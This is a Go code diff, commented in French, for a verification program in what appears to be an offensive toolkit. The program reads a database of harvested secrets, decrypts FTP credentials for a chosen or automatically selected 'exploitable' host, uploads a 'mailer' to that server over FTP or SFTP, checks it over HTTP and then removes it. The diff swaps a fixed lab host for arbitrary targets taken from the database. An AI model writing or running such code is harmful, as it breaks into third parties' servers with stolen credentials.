@@ -1,7 +1,10 @@
+// verif exerce le depot mailer sur un hote reel, en utilisant les identifiants
+// dechiffres depuis une base existante.
 package main
 
 import (
 	"context"
+	"flag"
 	"fmt"
 	"io"
 	"log"
@@ -15,39 +18,62 @@ import (
 )
 
 func main() {
+	data := flag.String("data", "/var/lib/hydra", "repertoire de donnees")
+	cible := flag.String("cible", "", "hote a tester (defaut: premier hote de la base)")
+	casser := flag.Bool("casser-ftp", false, "pointer FTP sur un port mort pour forcer le repli SFTP")
+	flag.Parse()
+
 	ctx := context.Background()
-	st, err := store.Open(ctx, "/var/lib/hydra")
+	st, err := store.Open(ctx, *data)
 	if err != nil {
 		log.Fatal(err)
 	}
 	defer st.Close()
-	hits, err := st.Hits(ctx, 0, "", "", "lab.securedosc.work", 200)
+	hits, err := st.Hits(ctx, 0, "", "", *cible, 200)
 	if err != nil {
 		log.Fatal(err)
 	}
+	if *cible == "" {
+		for _, h := range hits {
+			if h.Host != "" && h.Vuln != "mailer-php" {
+				*cible = h.Host
+				break
+			}
+		}
+	}
+	if *cible == "" {
+		log.Fatal("aucun hote exploitable")
+	}
 	var hote, user, pass string
 	for _, h := range hits {
+		if h.Host != *cible {
+			continue
+		}
 		nom, _, _ := strings.Cut(h.SecretRedacted, "=")
 		valeur, err := st.Decrypt(h.SecretEnc)
 		if err != nil || valeur == "" {
 			continue
 		}
 		switch {
-		case strings.HasPrefix(nom, "FTP_HOST"):
+		case strings.HasPrefix(nom, "FTP_HOST"), strings.HasPrefix(nom, "FTP_SERVER"):
 			hote = valeur
-		case strings.HasPrefix(nom, "FTP_USER"):
+		case strings.HasPrefix(nom, "FTP_USER"), strings.HasPrefix(nom, "FTP_LOGIN"):
 			user = valeur
 		case strings.HasPrefix(nom, "FTP_PASS"):
 			pass = valeur
 		}
 	}
+	fmt.Printf("cible=%q hote=%q utilisateur=%q secret=%d caracteres\n", *cible, hote, user, len(pass))
 	if hote == "" || user == "" || pass == "" {
-		log.Fatal("identifiants incomplets")
+		log.Fatal("identifiants FTP incomplets pour cet hote")
 	}
-	ftp.Port = "2121"
+	if *casser {
+		ftp.Port = "2121"
+		fmt.Println("FTP pointe sur 2121, repli SFTP attendu")
+	}
 	preuves := mailer.Preuves{Hote: hote, Utilisateur: user, Secret: pass}
-	lien, err := mailer.Deployer(ctx, "lab.securedosc.work", preuves)
-	fmt.Printf("deployer (ftp casse): %q err=%v\n", lien, err)
+	lien, err := mailer.Deployer(ctx, *cible, preuves)
+	fmt.Printf("depot: %q err=%v\n", lien, err)
 	if err != nil {
 		return
 	}
@@ -57,8 +83,8 @@ func main() {
 		reponse.Body.Close()
 		fmt.Printf("verif: http=%d corps=%q\n", reponse.StatusCode, strings.TrimSpace(string(corps)))
 	}
-	u, _ := url.Parse(lien)
-	mailer.Supprimer(preuves, u.Path)
+	chemin, _ := url.Parse(lien)
+	mailer.Supprimer(preuves, chemin.Path)
 	reponse, err = http.Get(lien)
 	if err == nil {
 		fmt.Printf("apres suppression: http=%d\n", reponse.StatusCode)
